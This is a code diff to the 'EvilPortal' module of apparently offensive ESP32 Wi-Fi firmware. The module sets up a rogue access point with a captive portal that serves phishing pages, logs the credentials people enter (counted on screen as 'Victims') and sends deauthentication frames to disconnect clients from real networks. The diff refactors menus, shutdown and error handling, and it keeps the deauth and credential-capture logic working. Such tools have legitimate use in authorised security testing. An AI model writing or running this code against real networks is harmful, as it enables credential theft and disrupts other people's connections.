@@ -16,6 +16,11 @@ static DNSServer &sharedEvilPortalDnsServer() {
     return server;
 }
 
+static String clipPortalLine(const String &s, int maxChars) {
+    if (maxChars <= 3 || static_cast<int>(s.length()) <= maxChars) return s;
+    return s.substring(0, maxChars - 2) + "..";
+}
+
 EvilPortal::EvilPortal(
     String tssid, uint8_t channel, bool deauth, bool verifyPwd, bool autoMode, bool backgroundMode,
     String templateFile
@@ -30,13 +35,24 @@ EvilPortal::EvilPortal(
     if (!setup()) return;
     cleanlyStopWebUiForWiFiFeature();
     beginAP();
-    if (!_backgroundMode) { loop(); }
+    if (!_backgroundMode && _captiveHandler != nullptr && !returnToMenu) { loop(); }
 }
 
-EvilPortal::~EvilPortal() {}
+EvilPortal::~EvilPortal() {
+    if (_captiveHandler != nullptr) {
+        webServer.end();
+        webServer.reset();
+        _captiveHandler = nullptr;
+        if (dnsServer != nullptr) { dnsServer->stop(); }
+        wifiDisconnect();
+    }
+}
 
 void EvilPortal::CaptiveRequestHandler::handleRequest(AsyncWebServerRequest *request) {
-    AsyncResponseStream *response = request->beginResponseStream("text/html");
+    if (_portal == nullptr) {
+        request->send(503);
+        return;
+    }
     String url = request->url();
     if (url == "/") _portal->portalController(request);
     else if (url == "/post") _portal->credsController(request);
@@ -78,40 +94,35 @@ bool EvilPortal::setup() {
         return true;
     }
 
-    options = {
-        {"Custom Html", [this]() { loadCustomHtml(); }}
-    };
-    addOptionToMainMenu();
-
+    std::vector<Option> htmlOptions;
     if (!_verifyPwd) {
-        options.insert(options.begin(), {"Default", [this]() { loadDefaultHtml(); }});
+        htmlOptions.push_back({"Default", [this]() { loadDefaultHtml(); }});
     } else {
-        options.insert(options.begin(), {"Default", [this]() { loadDefaultHtml_one(); }});
+        htmlOptions.push_back({"Default", [this]() { loadDefaultHtml_one(); }});
     }
+    htmlOptions.push_back({"Custom Html", [this]() { loadCustomHtml(); }});
+    returnToMenu = false;
+    htmlOptions.push_back({"Main Menu", backToMenu});
 
-    loopOptions(options);
-    if (returnToMenu) return false;
-
-    if (_deauth) {
-        memcpy(deauth_frame, deauth_frame_default, sizeof(deauth_frame_default));
-        wsl_bypasser_send_raw_frame(&ap_record, _channel);
-    }
+    if (loopOptions(htmlOptions, MENU_TYPE_SUBMENU, "Evil Portal") < 0 || returnToMenu) return false;
 
     if (apName.isEmpty()) {
         if (bruceConfig.evilWifiNames.empty()) {
             apName_from_keyboard();
         } else {
-            options = {
-                {"Custom Wifi", [this]() { apName_from_keyboard(); }}
-            };
+            std::vector<Option> ssidOptions;
+            ssidOptions.reserve(bruceConfig.evilWifiNames.size() + 2);
+            ssidOptions.push_back({"Custom Wifi", [this]() { apName_from_keyboard(); }});
             for (const auto &_wifi : bruceConfig.evilWifiNames) {
-                options.emplace_back(_wifi.c_str(), [this, _wifi]() { this->apName = _wifi; });
+                ssidOptions.emplace_back(_wifi.c_str(), [this, _wifi]() { this->apName = _wifi; });
             }
-            loopOptions(options);
+            if (loopOptions(ssidOptions, MENU_TYPE_SUBMENU, "Portal SSID") < 0 || returnToMenu) {
+                return false;
+            }
         }
     }
 
-    options = {
+    std::vector<Option> gwOptions = {
         {"Default",
          [this]() {
              if (!apGateway.fromString(bruceConfig.evilPortalGatewayIp)) apGateway = IPAddress(172, 0, 0, 1);
@@ -120,13 +131,15 @@ bool EvilPortal::setup() {
         {"192.168.4.1", [this]() { apGateway = IPAddress(192, 168, 4, 1); }},
     };
 
-    loopOptions(options);
+    if (loopOptions(gwOptions, MENU_TYPE_SUBMENU, "Gateway IP") < 0 || returnToMenu) return false;
 
     Serial.println("Evil Portal output file: " + outputFile);
     return true;
 }
 
 void EvilPortal::beginAP() {
+    cleanlyStopWebUiForWiFiFeature();
+    wifiDisconnect();
     if (FORCE_RADIO_TEARDOWN_ON_SWITCH) {
         stopBLEStack();
         vTaskDelay(pdMS_TO_TICKS(80));
@@ -141,19 +154,35 @@ void EvilPortal::beginAP() {
         displayTextLine("Starting...");
     }
     if (_channel < 1 || _channel > 13) { _channel = 6; }
-    if (_verifyPwd) WiFi.mode(WIFI_MODE_APSTA);
-    else WiFi.mode(WIFI_MODE_AP);
+    const wifi_mode_t targetMode = _verifyPwd ? WIFI_MODE_APSTA : WIFI_MODE_AP;
+    if (!WiFi.mode(targetMode)) {
+        wifiDisconnect();
+        displayError("Failed to start WiFi AP", true);
+        returnToMenu = true;
+        return;
+    }
+    vTaskDelay(pdMS_TO_TICKS(50));
 
     if (!WiFi.softAPConfig(apGateway, apGateway, IPAddress(255, 255, 255, 0))) {
         Serial.println("[PORTAL] softAPConfig failed");
     }
     if (!WiFi.softAP(apName, emptyString, _channel)) {
         Serial.printf("[PORTAL] softAP failed for SSID '%s' on ch%d\n", apName.c_str(), _channel);
+        wifiDisconnect();
+        displayError("Failed to start Portal AP", true);
+        returnToMenu = true;
+        return;
     }
     wifiConnected = true;
 
-    int tmp = millis();
-    while (millis() - tmp < 3000) yield();
+    const uint32_t settleStart = millis();
+    while (millis() - settleStart < 500) { vTaskDelay(pdMS_TO_TICKS(20)); }
+
+    // Only arm deauth frame / channel AFTER the Wi-Fi AP interface is confirmed active.
+    if (_deauth) {
+        memcpy(deauth_frame, deauth_frame_default, sizeof(deauth_frame_default));
+        wsl_bypasser_send_raw_frame(&ap_record, _channel);
+    }
 
     setupRoutes();
     dnsServer->start(53, "*", WiFi.softAPIP());
@@ -283,14 +312,37 @@ void EvilPortal::setupRoutes() {
 
 void EvilPortal::restartWiFi(bool reset) {
     webServer.end();
-    dnsServer->stop();
-    vTaskDelay(100 / portTICK_PERIOD_MS);
-
+    webServer.reset();
     _captiveHandler = nullptr;
+    if (dnsServer != nullptr) { dnsServer->stop(); }
+    vTaskDelay(pdMS_TO_TICKS(100));
 
     wifiDisconnect();
-    WiFi.softAP(apName, emptyString, _channel);
-    vTaskDelay(100 / portTICK_PERIOD_MS);
+    if (!radioHasMemForWifi()) {
+        displayError("Low RAM: free BLE/SD first", true);
+        returnToMenu = true;
+        return;
+    }
+
+    const wifi_mode_t targetMode = _verifyPwd ? WIFI_MODE_APSTA : WIFI_MODE_AP;
+    if (!WiFi.mode(targetMode)) {
+        wifiDisconnect();
+        returnToMenu = true;
+        return;
+    }
+    (void)WiFi.softAPConfig(apGateway, apGateway, IPAddress(255, 255, 255, 0));
+    if (!WiFi.softAP(apName, emptyString, _channel)) {
+        wifiDisconnect();
+        returnToMenu = true;
+        return;
+    }
+    wifiConnected = true;
+    vTaskDelay(pdMS_TO_TICKS(100));
+
+    if (_deauth) {
+        memcpy(deauth_frame, deauth_frame_default, sizeof(deauth_frame_default));
+        wsl_bypasser_send_raw_frame(&ap_record, _channel);
+    }
 
     setupRoutes();
     dnsServer->start(53, "*", WiFi.softAPIP());
@@ -304,14 +356,33 @@ void EvilPortal::resetCapturedCredentials(void) { previousTotalCapturedCredentia
 void EvilPortal::loop() {
     if (_backgroundMode) return;
 
-    int lastDeauthTime = millis();
+    uint32_t lastDeauthTime = millis();
     bool shouldRedraw = true;
     bool exitPortal = false;
+    (void)check(EscPress);
+    (void)check(SelPress);
+
+    auto shutdownPortal = [&]() {
+        displayTextLine("Shutting down...");
+        vTaskDelay(pdMS_TO_TICKS(80));
+        webServer.end();
+        webServer.reset();
+        _captiveHandler = nullptr;
+        vTaskDelay(pdMS_TO_TICKS(100));
+        if (dnsServer != nullptr) { dnsServer->stop(); }
+        vTaskDelay(pdMS_TO_TICKS(50));
+        wifiDisconnect();
+        vTaskDelay(pdMS_TO_TICKS(50));
+    };
 
     while (true) {
         if (_pendingWifiRestart) {
             _pendingWifiRestart = false;
             restartWiFi();
+            if (returnToMenu || _captiveHandler == nullptr) {
+                shutdownPortal();
+                return;
+            }
             shouldRedraw = true;
         }
 
@@ -320,9 +391,10 @@ void EvilPortal::loop() {
             shouldRedraw = false;
         }
 
-        dnsServer->processNextRequest();
+        if (dnsServer != nullptr) { dnsServer->processNextRequest(); }
 
-        if (!isDeauthHeld && (millis() - lastDeauthTime) > 250 && _deauth) {
+        if (!isDeauthHeld && _deauth && (millis() - lastDeauthTime) > 250 &&
+            (WiFi.getMode() & WIFI_MODE_AP) != 0 && WiFi.AP.started()) {
             send_raw_frame(deauth_frame, 26);
             lastDeauthTime = millis();
         }
@@ -338,7 +410,8 @@ void EvilPortal::loop() {
         }
 
         if (check(EscPress)) {
-            options = {
+            exitPortal = false;
+            std::vector<Option> portalMenu = {
                 {"Exit Portal", [&exitPortal]() { exitPortal = true; }},
                 {"View Creds",
                  [this, &shouldRedraw]() {
@@ -348,7 +421,7 @@ void EvilPortal::loop() {
                              loopSD(*fs, false, "CSV", "/BruceEvilCreds");
                          } else {
                              displayTextLine("No credentials yet");
-                             vTaskDelay(1000);
+                             vTaskDelay(pdMS_TO_TICKS(1000));
                          }
                      }
                      shouldRedraw = true;
@@ -356,32 +429,23 @@ void EvilPortal::loop() {
                 {"Resume", [&shouldRedraw]() { shouldRedraw = true; }}
             };
 
-            loopOptions(options);
+            loopOptions(portalMenu, MENU_TYPE_SUBMENU, "Evil Portal");
             if (exitPortal) {
-                displayTextLine("Shutting down...");
-                vTaskDelay(100 / portTICK_PERIOD_MS);
-
-                webServer.end();
-                vTaskDelay(200 / portTICK_PERIOD_MS);
-
-                dnsServer->stop();
-                vTaskDelay(100 / portTICK_PERIOD_MS);
-
-                WiFi.mode(_originalWifiMode);
-                vTaskDelay(100 / portTICK_PERIOD_MS);
-
-                wifiDisconnect();
-                vTaskDelay(100 / portTICK_PERIOD_MS);
-
+                shutdownPortal();
                 return;
             }
             shouldRedraw = true;
         }
 
         if (verifyPass) {
-            wifiDisconnect();
+            drawScreen();
+            vTaskDelay(pdMS_TO_TICKS(1200));
             verifyPass = false;
+            shutdownPortal();
+            return;
         }
+
+        vTaskDelay(pdMS_TO_TICKS(10));
     }
 }
 
@@ -442,22 +506,21 @@ void EvilPortal::checkAndExtendDuration() {
 void EvilPortal::drawScreen() {
     drawMainBorderWithTitle("EVIL PORTAL");
 
-    String subtitle = "AP: " + apName.substring(0, 30);
-    if (apName.length() > 30) subtitle += "...";
-    printSubtitle(subtitle);
+    const int maxChars = (tftWidth - 2 * BORDER_PAD_X) / (LW * FP);
+    printSubtitle(clipPortalLine("AP: " + apName, maxChars));
 
     String apIp = WiFi.softAPIP().toString();
     padprintln("");
     if (bruceConfig.evilPortalEndpoints.showEndpoints) {
         if (bruceConfig.evilPortalEndpoints.allowGetCreds) {
-            padprintln("-> " + apIp + bruceConfig.evilPortalEndpoints.getCredsEndpoint + " -> get creds");
+            padprintln(clipPortalLine("GET: " + apIp + bruceConfig.evilPortalEndpoints.getCredsEndpoint, maxChars));
         } else {
-            padprintln("-> cred access disabled");
+            padprintln("Cred access: OFF");
         }
         if (bruceConfig.evilPortalEndpoints.allowSetSsid) {
-            padprintln("-> " + apIp + bruceConfig.evilPortalEndpoints.setSsidEndpoint + " -> set ssid");
+            padprintln(clipPortalLine("SSID: " + apIp + bruceConfig.evilPortalEndpoints.setSsidEndpoint, maxChars));
         } else {
-            padprintln("-> SSID change disabled");
+            padprintln("SSID change: OFF");
         }
     } else {
         padprintln("Endpoints hidden");
@@ -465,51 +528,52 @@ void EvilPortal::drawScreen() {
     padprintln("");
 
     padprintln("Captive Portal: ACTIVE");
-    padprintln("Notifications: ENABLED");
-
-    if (!_verifyPwd) {
-        padprint("Victims: " + String(totalCapturedCredentials));
-    } else {
-        padprint("Attempt: " + String(totalCapturedCredentials));
-    }
     String passMode = "";
     switch (bruceConfig.evilPortalPasswordMode) {
         case FULL_PASSWORD: passMode = "Full"; break;
-        case FIRST_LAST_CHAR: passMode = "p******d"; break;
-        case HIDE_PASSWORD: passMode = "*hidden*"; break;
-        case SAVE_LENGTH: passMode = "Length only"; break;
+        case FIRST_LAST_CHAR: passMode = "p***d"; break;
+        case HIDE_PASSWORD: passMode = "Hidden"; break;
+        case SAVE_LENGTH: passMode = "Len"; break;
     }
-    padprintln("Pwd mode: " + passMode);
+    String statPrefix = _verifyPwd ? "Attempts: " : "Victims: ";
+    padprintln(clipPortalLine(statPrefix + String(totalCapturedCredentials) + " | Pwd: " + passMode, maxChars));
     printLastCapturedCredential();
     printDeauthStatus();
 }
 
 void EvilPortal::printLastCapturedCredential() {
-    while (lastCred.length()) {
+    const int maxChars = (tftWidth - 2 * BORDER_PAD_X) / (LW * FP);
+    const int bottomLimitY = tftHeight - BORDER_PAD_X - FP * LH - (LH * FP + 4);
+    while (lastCred.length() && tft.getCursorY() < bottomLimitY) {
         int newlineIndex = lastCred.indexOf('\n');
         if (newlineIndex > -1) {
-            padprintln(lastCred.substring(0, newlineIndex));
+            padprintln(clipPortalLine(lastCred.substring(0, newlineIndex), maxChars));
             lastCred.remove(0, newlineIndex + 1);
         } else {
-            padprint(lastCred);
+            padprintln(clipPortalLine(lastCred, maxChars));
             lastCred = "";
         }
     }
+    lastCred = "";
 }
 
 void EvilPortal::printDeauthStatus() {
     if (!_deauth || isDeauthHeld) {
-        printFootnote("Deauth OFF");
+        printCenterFootnote("Deauth OFF | ESC: Menu");
     } else {
-        tft.setTextColor(TFT_RED);
-        printFootnote("Deauth ON");
-        tft.setTextColor(bruceConfig.priColor);
+        tft.setTextColor(TFT_RED, bruceConfig.bgColor);
+        printCenterFootnote("Deauth ON | ESC: Menu");
+        tft.setTextColor(bruceConfig.priColor, bruceConfig.bgColor);
     }
 }
 
 void EvilPortal::loadCustomHtml() {
     getFsStorage(fsHtmlFile);
     htmlFileName = loopSD(*fsHtmlFile, true, "HTML", "/");
+    if (htmlFileName.length() < 5) {
+        loadDefaultHtml();
+        return;
+    }
     String fileBaseName =
         htmlFileName.substring(htmlFileName.lastIndexOf("/") + 1, htmlFileName.length() - 5);
     fileBaseName.toLowerCase();
